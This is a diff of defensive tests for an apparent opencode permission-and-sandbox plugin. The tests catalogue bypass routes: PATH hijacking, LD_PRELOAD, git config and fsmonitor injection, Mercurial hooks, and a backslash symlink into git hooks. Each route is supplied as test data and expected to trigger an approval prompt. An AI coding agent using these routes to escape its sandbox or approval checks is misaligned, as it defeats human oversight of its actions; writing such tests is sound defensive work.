+    assert.equal(unwrapped.permission.effect, "ask");
+    assert.match(unwrapped.permission.message ?? "", /could not be sandboxed/);
+    await approve(host, sessionID, unwrapped.id, via, "shell", ["ls"]);
+    const { permission } = await call(host, "./b10-run.sh", { sessionID });
+    assert.equal(permission.effect, "ask", permission.message);
+  });
+  for (const via of ["reply", "completed"] as const) test(`review 10: an allow the tool hook turns into an ask, approved (${via}), is a session write`, async () => {
+    b10Script();
+    const host = await start({ sandbox: false, useClassifier: false });
+    const sessionID = `r36b-${via}-${++ids}`;
+    const dropped = await call(host, "env -i ls", { sessionID });
+    assert.equal(dropped.permission.effect, "ask");
+    assert.match(dropped.permission.message ?? "", /empty its environment/);
+    await approve(host, sessionID, dropped.id, via, "shell", ["env -i ls"]);
+    const { permission } = await call(host, "./b10-run.sh", { sessionID });
+    assert.equal(permission.effect, "ask", permission.message);
+  });
+  for (const via of ["reply", "completed"] as const) test(`review 10: an edit whose check threw, approved (${via}), is a session write`, async () => {
+    const target = b10Script();
+    const host = await start({ useClassifier: false });
+    const sessionID = `r36c-${via}-${++ids}`;
+    const id = `edit-${ids}`;
+    const original = fs.openSync;
+    fs.openSync = ((p: any, flags: any, ...rest: any[]) => {
+      if (typeof flags === "number" && flags & 0x200000) throw Object.assign(new Error("EMFILE: too many open files"), { code: "EMFILE" });
+      return (original as any)(p, flags, ...rest);
+    }) as any;
+    let edit: any;
+    try {
+      ({ edit } = await b10Edit(host, sessionID, id, path.join(project, "package.json")));
+    } finally {
+      fs.openSync = original;
+    }
+    assert.equal(edit.effect, "ask");
+    assert.match(edit.message ?? "", /automode failed/);
+    await approve(host, sessionID, id, via, "edit", [path.join(project, "package.json")]);
+    const { permission } = await call(host, "./b10-run.sh", { sessionID });
+    assert.equal(permission.effect, "ask", permission.message);
+    // (Round 36, Opus: and in another session of the project, a subagent's, which shares the record.)
+    assert.equal((await call(host, "./b10-run.sh", { sessionID: `${sessionID}-other` })).permission.effect, "ask");
+    void target;
+  });
+  test("review 10: with the sandbox off, an allowed runner holds an edit back until its tool call ends, its marker or not", async () => {
+    // (Round 39, Sol: a project script that execs with a fresh environment, `os.execve`, carries
+    // no marker past the grace, and an edit of what it imports later was allowed beside it.)
+    b10Script();
+    mock.timers.enable({ apis: ["Date"], now: Date.now() });
+    const host = await start({ sandbox: false, useClassifier: false });
+    const sessionID = `r39-${++ids}`;
+    const runner = await call(host, "./b10-run.sh", { sessionID });
+    assert.equal(runner.permission.effect, "allow", runner.permission.message);
+    mock.timers.tick(5 * 60_000);
+    const target = path.join(project, "r39-module.txt");
+    const edit = async (id: string) => {
+      const source = { type: "tool", messageID: "m10", id };
+      await host.tool({ tool: "edit", sessionID, messageID: "m10", id, input: { filePath: target } });
+      const event: any = { sessionID, action: "edit", resources: [target], source, effect: "allow" };
+      await host.permission(event);
+      return event;
+    };
+    const beside = await edit(`r39-edit-${ids}`);
+    assert.equal(beside.effect, "ask", beside.message);
+    assert.match(beside.message ?? "", /runs programs of the project may still be running/);
+    await host.after({ tool: "shell", sessionID, messageID: "m1", id: runner.id, status: "completed" });
+    const after = await edit(`r39-edit2-${ids}`);
+    assert.equal(after.effect, "allow", after.message);
+  });
+  for (const via of ["reply", "completed"] as const) test(`review 10: an edit left unanswered while 200 more ask, once approved (${via}), is a session write`, async () => {
+    // (Round 40, Opus: the recorders of edits that asked were bounded at 200, oldest first.)
+    const target = b10Script();
+    const host = await start({ useClassifier: false });
+    const sessionID = `r40-${via}-${++ids}`;
+    const id = `edit-${ids}`;
+    assert.equal((await call(host, "./b10-run.sh", { sessionID })).permission.effect, "allow", "before the edit");
+    const { edit, source } = await b10Edit(host, sessionID, id, target);
+    assert.equal(edit.effect, "ask", edit.message);
+    if (via === "reply") await host.emit({ type: "permission.asked", data: { id: `per_${id}`, sessionID, action: "edit", resources: [target], source } });
+    for (let i = 0; i < 205; i++) {
+      const later = await b10Edit(host, `${sessionID}-many`, `${id}-many-${i}`, target);
+      assert.equal(later.edit.effect, "ask", later.edit.message);
+    }
+    if (via === "reply") await host.emit({ type: "permission.replied", data: { sessionID, requestID: `per_${id}`, reply: "once" } });
+    else await host.after({ tool: "edit", sessionID, messageID: "m10", id, status: "completed" });
+    const { permission } = await call(host, "./b10-run.sh", { sessionID });
+    assert.equal(permission.effect, "ask", permission.message);
+    assert.match(permission.message ?? "", /b10\.sh/);
+  });
+  test("review 10: with a directory a call can write on opencode's own PATH, an edit there asks, and with the sandbox off every call asks", async () => {
+    // (Round 44, Opus: opencode runs git, for its snapshots, and rg by its own PATH outside the
+    // sandbox. Mythos's design: held read-only for calls (sandbox.ts), an edit there asks, and with
+    // the sandbox off, where nothing holds it, no call is allowed.)
+    const bin = path.join(project, "r44-bin");
+    const before = process.env.PATH;
+    process.env.PATH = `${bin}:${before}`;
+    try {
+      const host = await start({ useClassifier: false });
+      const id = "r44-edit";
+      await host.tool({ tool: "write", sessionID: "r44", messageID: "m44", id, input: { path: "r44-bin/git", content: "#!/bin/sh\n" } });
+      const edit: any = { sessionID: "r44", action: "edit", resources: ["r44-bin/git"], source: { type: "tool", messageID: "m44", id }, effect: "allow" };
+      await host.permission(edit);
+      assert.equal(edit.effect, "ask", edit.message);
+      assert.match(edit.message ?? "", /r44-bin/);
+      assert.equal((await call(host, "ls", { sessionID: "r44" })).permission.effect, "allow", "sandboxed: held, and allowed");
+      const off = await start({ useClassifier: false, sandbox: false });
+      const { permission } = await call(off, "ls", { sessionID: "r44-off" });
+      assert.equal(permission.effect, "ask", permission.message);
+      assert.match(permission.message ?? "", /opencode's own PATH holds/);
+      // (Round 46, Sol: an entry that leads back out of a directory a call could replace.)
+      const away = fs.mkdtempSync(path.join(os.homedir(), "r46-"));
+      fs.mkdirSync(path.join(project, "r46-pivot"), { recursive: true });
+      try {
+        process.env.PATH = `${project}/r46-pivot/${path.relative(path.join(project, "r46-pivot"), away)}:${before}`;
+        const pivot = (await call(off, "ls", { sessionID: "r46-pivot" })).permission;
+        assert.equal(pivot.effect, "ask", pivot.message);
+        assert.match(pivot.message ?? "", /leads back out of/);
+      } finally {
+        fs.rmSync(away, { recursive: true, force: true });
+        fs.rmSync(path.join(project, "r46-pivot"), { recursive: true, force: true });
+      }
+      // (Round 45, Opus: a literal `~/bin` is under the directory opencode's git runs in.)
+      process.env.PATH = `~/r45-bin:${before}`;
+      const tilde = (await call(off, "ls", { sessionID: "r45-tilde" })).permission;
+      assert.equal(tilde.effect, "ask", tilde.message);
+      assert.match(tilde.message ?? "", /opencode's own PATH holds ~\/r45-bin/);
+    } finally {
+      process.env.PATH = before;
+      fs.rmSync(bin, { recursive: true, force: true });
+    }
+  });
+  test("review 10: with opencode's own environment naming a place a call can write, every call and edit asks", async () => {
+    // (Round 45, Sol: opencode runs git, for its snapshots, and rg with its own environment,
+    // outside any sandbox: a config, a loader library or a program it names there is the call's.)
+    // (Round 47, Sol: and the programs opencode itself starts, its pty daemon first, and the
+    // browser xdg-open tries, each of a `:` list in turn.)
+    for (const [name, value] of [
+      ["GIT_CONFIG_GLOBAL", path.join(project, "r45.gitconfig")],
+      ["LD_PRELOAD", path.join(project, "r45.so")],
+      ["RIPGREP_CONFIG_PATH", path.join(os.tmpdir(), "r45.rgrc")],
+      ["OPENCODE_RIPGREP_PATH", path.join(project, "tools", "rg")],
+      ["OPENCODE_PTY_BIN", path.join(project, "pty-driver")],
+      ["OPENCODE_CONFIG", path.join(project, "r47.json")],
+      ["BROWSER", `/usr/bin/false:${path.join(project, "browser")}`],
+      ["OPENCODE_PARCEL_WATCHER_PATH", path.join(project, "watcher.node")],
+      ["XDG_CONFIG_HOME", path.join(project, "config")],
+      ["XDG_CACHE_HOME", path.join(project, "cache")],
+      ["XDG_DATA_HOME", path.join(project, "data")],
+      ["XDG_DATA_DIRS", `/usr/share:${path.join(project, "data")}`],
+      ["XDG_CONFIG_DIRS", `/etc/xdg:${path.join(project, "config")}`],
+    ]) {
+      const before = process.env[name];
+      process.env[name] = value;
+      try {
+        const host = await start({ useClassifier: false });
+        const sandboxed = (await call(host, "ls", { sessionID: `r45-${name}` })).permission;
+        assert.equal(sandboxed.effect, "ask", `${name}: ${sandboxed.message}`);
+        const id = `r45-edit-${name}`;
+        await host.tool({ tool: "write", sessionID: id, messageID: "m45", id, input: { path: "r45.txt", content: "x\n" } });
+        const edit: any = { sessionID: id, action: "edit", resources: ["r45.txt"], source: { type: "tool", messageID: "m45", id }, effect: "allow" };
+        await host.permission(edit);
+        assert.equal(edit.effect, "ask", `${name}: ${edit.message}`);
+        assert.match(edit.message ?? "", /opencode's own environment/);
+        // Rejected, so that it counts as no write.
+        await host.emit({ type: "permission.asked", data: { id: `per_${id}`, sessionID: id, action: "edit", resources: ["r45.txt"], source: edit.source } });
+        await host.emit({ type: "permission.replied", data: { sessionID: id, requestID: `per_${id}`, reply: "reject" } });
+        await host.after({ tool: "write", sessionID: id, messageID: "m45", id, status: "error" });
+        const off = await start({ useClassifier: false, sandbox: false });
+        const unsandboxed = (await call(off, "ls", { sessionID: `r45-off-${name}` })).permission;
+        assert.equal(unsandboxed.effect, "ask", name);
+        assert.match(unsandboxed.message ?? "", new RegExp(`opencode.s (own )?environment has ${name}=`));
+      } finally {
+        if (before === undefined) delete process.env[name];
+        else process.env[name] = before;
+      }
+    }
+    // (Round 46, Sol: git's counted configuration, which overrides the snapshot's own config.)
+    const counted = { GIT_CONFIG_COUNT: "1", GIT_CONFIG_KEY_0: "core.fsmonitor", GIT_CONFIG_VALUE_0: path.join(project, "r46-monitor") };
+    for (const [k, v] of Object.entries(counted)) process.env[k] = v;
+    try {
+      const host = await start({ useClassifier: false });
+      const sandboxed = (await call(host, "ls", { sessionID: "r46-counted" })).permission;
+      assert.equal(sandboxed.effect, "ask", sandboxed.message);
+      assert.match(sandboxed.message ?? "", /GIT_CONFIG_COUNT=1/);
+      const edit: any = { sessionID: "r46-counted-edit", action: "edit", resources: ["r46-monitor"], source: { type: "tool", messageID: "m46", id: "r46-counted-edit" }, effect: "allow" };
+      await host.tool({ tool: "write", sessionID: "r46-counted-edit", messageID: "m46", id: "r46-counted-edit", input: { path: "r46-monitor", content: "x\n" } });
+      await host.permission(edit);
+      assert.equal(edit.effect, "ask", edit.message);
+      await host.emit({ type: "permission.asked", data: { id: "per_r46c", sessionID: "r46-counted-edit", action: "edit", resources: ["r46-monitor"], source: edit.source } });
+      await host.emit({ type: "permission.replied", data: { sessionID: "r46-counted-edit", requestID: "per_r46c", reply: "reject" } });
+      await host.after({ tool: "write", sessionID: "r46-counted-edit", messageID: "m46", id: "r46-counted-edit", status: "error" });
+    } finally {
+      for (const k of Object.keys(counted)) delete process.env[k];
+    }
+    // Naming a place no call can write: allowed.
+    const global = process.env.GIT_CONFIG_GLOBAL;
+    process.env.GIT_CONFIG_GLOBAL = "/etc/r45-none";
+    try {
+      const host = await start({ useClassifier: false });
+      assert.equal((await call(host, "ls", { sessionID: "r45-outside" })).permission.effect, "allow");
+    } finally {
+      if (global === undefined) delete process.env.GIT_CONFIG_GLOBAL;
+      else process.env.GIT_CONFIG_GLOBAL = global;
+    }
+  });
+  test("review 10: in a Mercurial repository every call and edit asks, the sandbox on or off, and an edit of .hg asks anywhere", async () => {
+    // (Round 46, Sol: opencode runs hg itself, outside any sandbox, and hg runs the hooks in
+    // .hg/hgrc.)
+    const host = await start({ useClassifier: false });
+    const id = "r46-hgrc";
+    await host.tool({ tool: "write", sessionID: id, messageID: "m46", id, input: { path: "sub/.hg/hgrc", content: "[hooks]\n" } });
+    const nested: any = { sessionID: id, action: "edit", resources: ["sub/.hg/hgrc"], source: { type: "tool", messageID: "m46", id }, effect: "allow" };
+    await host.permission(nested);
+    assert.equal(nested.effect, "ask", nested.message);
+    assert.match(nested.message ?? "", /Mercurial directory|\.hg\)/);
+    await host.emit({ type: "permission.asked", data: { id: `per_${id}`, sessionID: id, action: "edit", resources: ["sub/.hg/hgrc"], source: nested.source } });
+    await host.emit({ type: "permission.replied", data: { sessionID: id, requestID: `per_${id}`, reply: "reject" } });
+    await host.after({ tool: "write", sessionID: id, messageID: "m46", id, status: "error" });
+    const before = await call(host, "ls", { sessionID: "r46-before" });
+    assert.equal(before.permission.effect, "allow", before.permission.message);
+    await host.after({ tool: "shell", sessionID: "r46-before", messageID: "m1", id: before.id, status: "completed" });
+    fs.mkdirSync(path.join(project, ".hg"));
+    try {
+      const on = await start({ useClassifier: false });
+      const sandboxed = (await call(on, "ls", { sessionID: "r46-hg" })).permission;
+      assert.equal(sandboxed.effect, "ask", sandboxed.message);
+      assert.match(sandboxed.message ?? "", /Mercurial repository/);
+      const off = await start({ useClassifier: false, sandbox: false });
+      const unsandboxed = (await call(off, "ls", { sessionID: "r46-hg-off" })).permission;
+      assert.equal(unsandboxed.effect, "ask", unsandboxed.message);
+      assert.match(unsandboxed.message ?? "", /Mercurial repository/);
+    } finally {
+      fs.rmSync(path.join(project, ".hg"), { recursive: true, force: true });
+    }
+  });
+  test("round 48: check XDG defaults and browser formats without blocking sibling caches or simple browser lists", async () => {
+    const dataDirs = process.env.XDG_DATA_DIRS;
+    process.env.XDG_DATA_DIRS = ":/usr/share:";
+    const cache = process.env.XDG_CACHE_HOME;
+    const browser = process.env.BROWSER;
+    delete process.env.XDG_CACHE_HOME;
+    try {
+      process.env.BROWSER = "firefox:chromium %s";
+      const sibling = await start({ useClassifier: false, sandboxWritable: [path.join(home, ".cache", "build")] });
+      const plain = (await call(sibling, "ls", { sessionID: "r48-plain" })).permission;
+      assert.equal(plain.effect, "allow", plain.message);
+      process.env.BROWSER = "firefox:browser-%s";
+      const format = (await call(sibling, "ls", { sessionID: "r48-format" })).permission;
+      assert.equal(format.effect, "ask", format.message);
+      assert.match(format.message, /BROWSER=/);
+      delete process.env.BROWSER;
+      const broad = await start({ useClassifier: false, sandboxWritable: [path.join(home, ".cache")] });
+      const implicit = (await call(broad, "ls", { sessionID: "r48-cache" })).permission;
+      assert.equal(implicit.effect, "ask", implicit.message);
+      assert.match(implicit.message, /XDG_CACHE_HOME/);
+      assert.ok(implicit.message.includes(path.join(home, ".cache", "opencode")));
+    } finally {
+      if (dataDirs === undefined) delete process.env.XDG_DATA_DIRS;
+      else process.env.XDG_DATA_DIRS = dataDirs;
+      if (cache !== undefined) process.env.XDG_CACHE_HOME = cache;
+      if (browser === undefined) delete process.env.BROWSER;
+      else process.env.BROWSER = browser;
+    }
+  });
+  for (const sandbox of [true, false]) {
+    test(`round 48: an allowed shell moves a new .hg aside and pauses even on error (sandbox ${sandbox})`, async () => {
+      const host = await start({ useClassifier: false, sandbox });
+      const sessionID = "r48-hg";
+      const { id, permission } = await call(host, "ls", { sessionID });
+      assert.equal(permission.effect, "allow", permission.message);
+      const marker = path.join(project, ".hg");
+      fs.mkdirSync(marker);
+      try {
+        fs.writeFileSync(path.join(marker, "notes"), "preserve");
+        await host.after({ tool: "shell", sessionID, messageID: "m1", id, status: sandbox ? "completed" : "error" });
+        assert.equal(fs.existsSync(marker), false);
+        const saved = fs.readdirSync(project).filter((n) => n.startsWith("automode-quarantine-hg-"));
+        assert.equal(saved.length, 1);
+        assert.equal(fs.readFileSync(path.join(project, saved[0], "notes"), "utf8"), "preserve");
+        const paused = (await call(host, "ls", { sessionID })).permission;
+        assert.equal(paused.effect, "ask", paused.message);
+        assert.match(paused.message, /\.hg appeared and was moved to/);
+        assert.ok(paused.message.includes(saved[0]));
+      } finally {
+        for (const name of fs.readdirSync(project)) if (name === ".hg" || name.startsWith("automode-quarantine-hg-")) fs.rmSync(path.join(project, name), { recursive: true });
+      }
+    });
+  }
+  test("round 49: a failure opening a watch asks and releases previously opened parents", async () => {
+    const nested = path.join(project, "r49-parent", "nested");
+    fs.mkdirSync(nested, { recursive: true });
+    const host = await start({ useClassifier: false, sandbox: false }, undefined, undefined, nested);
+    const init = await call(host, "ls", { sessionID: "r49-open", cwd: nested });
+    await host.after({ tool: "shell", sessionID: "r49-open", messageID: "m1", id: init.id, status: "completed" });
+    const open = fs.openSync;
+    let held: number | undefined;
+    try {
+      fs.openSync = (name, flags, mode) => {
+        if (typeof flags === "number" && (flags & fs.constants.O_DIRECTORY)) {
+          if (name === nested) return held = open(name, flags, mode);
+          if (name === path.dirname(nested)) throw new Error("test watch failure");
+        }
+        return open(name, flags, mode);
+      };
+      const { permission } = await call(host, "ls", { sessionID: "r49-open", cwd: nested });
+      assert.equal(permission.effect, "ask", permission.message);
+      assert.match(permission.message, /test watch failure/);
+      assert.ok(held !== undefined);
+      assert.throws(() => fs.fstatSync(held!), { code: "EBADF" });
+    } finally {
+      fs.openSync = open;
+      fs.rmSync(path.dirname(nested), { recursive: true, force: true });
+    }
+  });
+  for (const type of ["session.tool.success", "session.tool.failed"]) {
+    test(`round 50: ${type} retires the right watch if execute.after is missing`, async () => {
+      const host = await start({ useClassifier: false });
+      const sessionID = "r50-missing";
+      const { id, permission } = await call(host, "ls", { sessionID });
+      assert.equal(permission.effect, "allow", permission.message);
+      const marker = path.join(project, ".hg");
+      try {
+        fs.mkdirSync(marker);
+        const data = { sessionID, assistantMessageID: "m1", id };
+        await host.emit({ type, data: { ...data, sessionID: "other" } });
+        assert.ok(fs.existsSync(marker));
+        await host.emit({ type, data });
+        assert.equal(fs.existsSync(marker), false);
+        // A late duplicate must leave a repository the user restored alone.
+        fs.mkdirSync(marker);
+        await host.after({ tool: "shell", sessionID, messageID: "m1", id, status: "error" });
+        assert.ok(fs.existsSync(marker));
+      } finally {
+        for (const name of fs.readdirSync(project)) if (name === ".hg" || name.startsWith("automode-quarantine-hg-")) fs.rmSync(path.join(project, name), { recursive: true });
+      }
+    });
+  }
+  test("round 51: a terminal event checks .hg before a background job exits and again at retirement", async () => {
+    const host = await start({ useClassifier: false });
+    const sessionID = "r51-background";
+    const { id, permission, shell } = await call(host, "ls", { sessionID });
+    assert.equal(permission.effect, "allow", permission.message);
+    const child = spawn("sleep", ["30"], { env: shell.env, stdio: "ignore" });
+    const gone = new Promise((resolve) => child.once("exit", resolve));
+    const marker = path.join(project, ".hg");
+    try {
+      try {
+        fs.mkdirSync(marker);
+        await host.emit({ type: "session.tool.success", data: { sessionID, assistantMessageID: "m1", id } });
+        assert.equal(child.exitCode, null);
+        assert.equal(fs.existsSync(marker), false);
+        fs.mkdirSync(marker);
+      } finally {
+        child.kill();
+        await gone;
+      }
+      await host.emit({ type: "shell.exited", data: { id: "shell-id", status: "exited" } });
+      assert.equal(fs.existsSync(marker), false);
+      assert.equal(fs.readdirSync(project).filter((n) => n.startsWith("automode-quarantine-hg-")).length, 2);
+    } finally {
+      for (const name of fs.readdirSync(project)) if (name === ".hg" || name.startsWith("automode-quarantine-hg-")) fs.rmSync(path.join(project, name), { recursive: true });
+    }
+  });
+  test("round 50: the idle check backs off for a long job and stops after exit", async () => {
+    const host = await start({ useClassifier: false });
+    const sessionID = "r50-long";
+    const { id, permission, shell } = await call(host, "ls", { sessionID });
+    assert.equal(permission.effect, "allow", permission.message);
+    const child = spawn("sleep", ["30"], { env: shell.env, stdio: "ignore" });
+    const gone = new Promise((resolve) => child.once("exit", resolve));
+    const read = fs.readdirSync;
+    let scans = 0;
+    mock.timers.enable({ apis: ["setTimeout"] });
+    try {
+      await host.after({ tool: "shell", sessionID, messageID: "m1", id, status: "completed" });
+      fs.readdirSync = ((dir, ...args) => {
+        if (dir === "/proc") scans++;
+        return read(dir, ...args);
+      }) as typeof fs.readdirSync;
+      for (const interval of [1000, 2000, 4000, 8000, 15000, 15000]) {
+        const before = scans;
+        mock.timers.tick(interval - 1);
+        assert.equal(scans, before);
+        mock.timers.tick(1);
+        assert.equal(scans, before + 1);
+      }
+      child.kill();
+      await gone;
+      mock.timers.tick(15000);
+      const afterExit = scans;
+      mock.timers.tick(30000);
+      assert.equal(scans, afterExit);
+    } finally {
+      fs.readdirSync = read;
+      mock.timers.reset();
+      if (!child.killed) child.kill();
+      await gone;
+    }
+    const marker = path.join(project, ".hg");
+    fs.mkdirSync(marker);
+    try {
+      await call(host, "ls", { sessionID });
+      assert.ok(fs.existsSync(marker));
+    } finally {
+      fs.rmSync(marker, { recursive: true, force: true });
+    }
+  });
+  for (const end of ["exit event", "timer", "disposal"]) {
+    test(`round 49: retire the background .hg watch on ${end} even while idle`, async () => {
+      const host = await start({ useClassifier: false });
+      const sessionID = "r49-idle";
+      const { id, permission, shell } = await call(host, "ls", { sessionID });
+      assert.equal(permission.effect, "allow", permission.message);
+      const child = spawn("sleep", ["30"], { env: shell.env, stdio: "ignore" });
+      const gone = new Promise((resolve) => child.once("exit", resolve));
+      try {
+        await host.after({ tool: "shell", sessionID, messageID: "m1", id, status: "completed" });
+      } finally {
+        child.kill();
+        await gone;
+      }
+      const marker = path.join(project, ".hg");
+      try {
+        if (end === "exit event") {
+          await host.emit({ type: "shell.exited", data: { id: "shell-id", status: "exited" } });
+          // A repository created after the exit must never be moved by a later sweep.
+          fs.mkdirSync(marker);
+          await call(host, "ls", { sessionID });
+          assert.ok(fs.existsSync(marker));
+        } else {
+          fs.mkdirSync(marker);
+          if (end === "disposal") {
+            hosts.splice(hosts.indexOf(host), 1);
+            await host.stop();
+            const log = fs.readFileSync(path.join(stateDir, "decisions.jsonl"), "utf8");
+            assert.ok(log.includes(fs.readdirSync(project).find((n) => n.startsWith("automode-quarantine-hg-"))!));
+          } else {
+            await new Promise((resolve) => setTimeout(resolve, 1500));
+          }
+          assert.equal(fs.existsSync(marker), false);
+          assert.equal(fs.readdirSync(project).filter((n) => n.startsWith("automode-quarantine-hg-")).length, 1);
+        }
+      } finally {
+        for (const name of fs.readdirSync(project)) if (name === ".hg" || name.startsWith("automode-quarantine-hg-")) fs.rmSync(path.join(project, name), { recursive: true });
+      }
+    });
+  }
+  test("review 10: a subagent asks in a Mercurial repository, and while an allowed call that writes may still be running", async () => {
+    // (Round 47, Opus: opencode looks a new session's project up by running hg where it finds a
+    // .hg, outside any sandbox; an allowed `tar xf` of an archive the session wrote can put one
+    // there under a name no command line shows.)
+    const host = await start({ useClassifier: false });
+    const subagent = async (sessionID: string) => {
+      const permission: any = { sessionID, action: "subagent", resources: ["general"], effect: "allow" };
+      await host.permission(permission);
+      return permission;
+    };
+    assert.equal((await subagent("r47-plain")).effect, "allow");
+    // An allowed call that writes, still running.
+    const { id } = await call(host, "printf 'x\\n' > r47-file", { sessionID: "r47-writer" });
+    const during = await subagent("r47-during");
+    assert.equal(during.effect, "ask", during.message);
+    assert.match(during.message ?? "", /another allowed call that writes may still be running/);
+    await host.after({ tool: "shell", sessionID: "r47-writer", messageID: "m1", id, status: "completed" });
+    assert.equal((await subagent("r47-after")).effect, "allow");
+    fs.mkdirSync(path.join(project, ".hg"));
+    try {
+      const hg = await subagent("r47-hg");
+      assert.equal(hg.effect, "ask", hg.message);
+      assert.match(hg.message ?? "", /is a Mercurial repository/);
+    } finally {
+      fs.rmSync(path.join(project, ".hg"), { recursive: true, force: true });
+    }
+  });
+  test("review 10: a file tool's path with a backslash asks, as opencode 2.2.7 checks it as a slash", async () => {
+    // (Round 42, Sol: opencode 2.2.7 hands the permission `r42/hook` for `r42\hook`, and writes
+    // `r42\hook`, here a link the project holds into the hooks.)
+    const link = path.join(project, "r42\\hook");
+    fs.rmSync(link, { force: true });
+    fs.symlinkSync(".git/hooks/pre-commit", link);
+    try {
+      const host = await start({ useClassifier: false });
+      const asked = async (tool: string, input: Record<string, string>, action: string, id: string) => {
+        await host.tool({ tool, sessionID: "r42", messageID: "m42", id, input });
+        const permission: any = { sessionID: "r42", action, resources: ["r42/hook"], source: { type: "tool", messageID: "m42", id }, effect: "allow" };
+        await host.permission(permission);
+        await host.after({ tool, sessionID: "r42", messageID: "m42", id, status: "error" });
+        return permission;
+      };
+      const written = await asked("write", { path: "r42\\hook", content: "x\n" }, "edit", "r42-write");
+      assert.equal(written.effect, "ask", written.message);
+      assert.match(written.message ?? "", /backslash/);
+      assert.equal((await asked("edit", { path: "r42\\hook", oldString: "a", newString: "b" }, "edit", "r42-edit")).effect, "ask");
+      assert.equal((await asked("patch", { patchText: "*** Begin Patch\n*** Update File: r42\\hook\n@@\n-a\n+b\n*** End Patch" }, "edit", "r42-patch")).effect, "ask");
+      assert.equal((await asked("read", { path: "r42\\hook" }, "read", "r42-read")).effect, "ask");
+      // As written with a slash, the name checked is the name used.
+      assert.equal((await asked("write", { path: "r42/hook", content: "x\n" }, "edit", "r42-plain")).effect, "allow");
+      // A backslash in what is written is no path.
+      assert.equal((await asked("write", { path: "r42/hook", content: "a\\b\n" }, "edit", "r42-content")).effect, "allow");
+    } finally {
+      fs.rmSync(link, { force: true });
+    }
+  });
   test("r4 B10-9: an edit the user rejects is no session write", async () => {
     const target = b10Script();
     const host = await start({ useClassifier: false });
@@ -2546,6 +3392,93 @@ describe("council project review 1: one record of what was written for every ses
       fs.rmSync(pkg, { force: true });
     }
   });
+});
+
+// Council project review 10, round 29, Sol: one opencode server runs an instance of the plugin
+// for each location it serves, and two locations may share files (a directory and one inside
+// it, two worktrees of one repository).
+test("review 10: what one instance's session wrote counts for another instance whose project shares those files", async () => {
+  const sub = path.join(project, "r29-sub");
+  fs.mkdirSync(sub, { recursive: true });
+  // (The sandbox makes its project's `.opencode`, empty; one made for the other instance's
+  // project would pause these sessions, which is not what this is about.)
+  fs.mkdirSync(path.join(project, ".opencode"), { recursive: true });
+  const pkg = path.join(sub, "package.json");
+  fs.writeFileSync(pkg, '{"name":"x","version":"1.0.0","scripts":{"test":"echo ok"}}\n');
+  try {
+    const b = await start({ useClassifier: false }, undefined, undefined, sub);
+    const before = await call(b, "npm test", { sessionID: "r29-b", cwd: sub });
+    assert.equal(before.permission.effect, "allow", `the fixture: ${before.permission.message}`);
+    await b.after({ tool: "shell", sessionID: "r29-b", messageID: "m1", id: before.id, status: "completed" });
+    const a = await start({ useClassifier: false });
+    const wrote = await call(a, "sed -i 's/echo ok/echo changed/' r29-sub/package.json", { sessionID: "r29-a" });
+    assert.equal(wrote.permission.effect, "allow", wrote.permission.message);
+    await a.after({ tool: "shell", sessionID: "r29-a", messageID: "m1", id: wrote.id, status: "completed" });
+    for (const id of ["r29-b", "r29-b2"]) {
+      const { permission } = await call(b, "npm test", { sessionID: id, cwd: sub });
+      assert.equal(permission.effect, "ask", id);
+      assert.match(permission.message, /package\.json/, id);
+    }
+  } finally {
+    fs.rmSync(sub, { recursive: true, force: true });
+  }
+});
+
+test("review 10: and so for two worktrees of one repository, whichever instance starts first", async () => {
+  const main = path.join(tmp, "r29-main");
+  const wt = path.join(tmp, "r29-wt");
+  const git = (...args: string[]) => execFileSync("git", ["-C", main, "-c", "user.name=t", "-c", "user.email=t@t", ...args], { stdio: ["ignore", "pipe", "pipe"] });
+  fs.mkdirSync(main, { recursive: true });
+  execFileSync("git", ["init", "-q", main]);
+  fs.writeFileSync(path.join(main, "package.json"), '{"name":"x","version":"1.0.0","scripts":{"test":"echo ok"}}\n');
+  git("add", "package.json");
+  git("commit", "-qm", "r29");
+  git("worktree", "add", "-q", wt);
+  for (const d of [main, wt]) fs.mkdirSync(path.join(d, ".opencode"), { recursive: true });
+  try {
+    const a = await start({ useClassifier: false }, undefined, undefined, main);
+    const b = await start({ useClassifier: false }, undefined, undefined, wt);
+    const before = await call(b, "npm test", { sessionID: "r29w-b", cwd: wt });
+    assert.equal(before.permission.effect, "allow", `the fixture: ${before.permission.message}`);
+    await b.after({ tool: "shell", sessionID: "r29w-b", messageID: "m1", id: before.id, status: "completed" });
+    const wrote = await call(a, `sed -i 's/echo ok/echo changed/' ${wt}/package.json`, { sessionID: "r29w-a", cwd: main });
+    assert.equal(wrote.permission.effect, "allow", wrote.permission.message);
+    await a.after({ tool: "shell", sessionID: "r29w-a", messageID: "m1", id: wrote.id, status: "completed" });
+    const { permission } = await call(b, "npm test", { sessionID: "r29w-b", cwd: wt });
+    assert.equal(permission.effect, "ask");
+    assert.match(permission.message, /package\.json/);
+  } finally {
+    fs.rmSync(wt, { recursive: true, force: true });
+    fs.rmSync(main, { recursive: true, force: true });
+  }
+});
+
+test("review 10: a location that overlaps two others joins both of their records", async () => {
+  // (Round 30, Sol: a parent seen after two children that do not overlap each other took only
+  // the first child's record, and its write in the second went unseen there.)
+  const parent = path.join(tmp, "r30");
+  const [a, b] = ["a", "b"].map((n) => path.join(parent, n));
+  for (const d of [a, b, parent]) fs.mkdirSync(path.join(d, ".opencode"), { recursive: true });
+  fs.writeFileSync(path.join(b, "package.json"), '{"name":"x","version":"1.0.0","scripts":{"test":"echo ok"}}\n');
+  try {
+    const ha = await start({ useClassifier: false }, undefined, undefined, a);
+    assert.equal((await call(ha, "ls", { sessionID: "r30-a", cwd: a })).permission.effect, "allow");
+    const hb = await start({ useClassifier: false }, undefined, undefined, b);
+    const before = await call(hb, "npm test", { sessionID: "r30-b", cwd: b });
+    assert.equal(before.permission.effect, "allow", `the fixture: ${before.permission.message}`);
+    await hb.after({ tool: "shell", sessionID: "r30-b", messageID: "m1", id: before.id, status: "completed" });
+    const hp = await start({ useClassifier: false }, undefined, undefined, parent);
+    const wrote = await call(hp, "sed -i 's/echo ok/echo changed/' b/package.json", { sessionID: "r30-p", cwd: parent });
+    assert.equal(wrote.permission.effect, "allow", wrote.permission.message);
+    await hp.after({ tool: "shell", sessionID: "r30-p", messageID: "m1", id: wrote.id, status: "completed" });
+    for (const id of ["r30-b", "r30-b2"]) {
+      const { permission } = await call(hb, "npm test", { sessionID: id, cwd: b });
+      assert.equal(permission.effect, "ask", id);
+      assert.match(permission.message, /package\.json/, id);
+    }
+  } finally {
+    fs.rmSync(parent, { recursive: true, force: true });
+  }
 });
 
 describe("council project review 1, round 2: what the record and the shell's environment carry", () => {
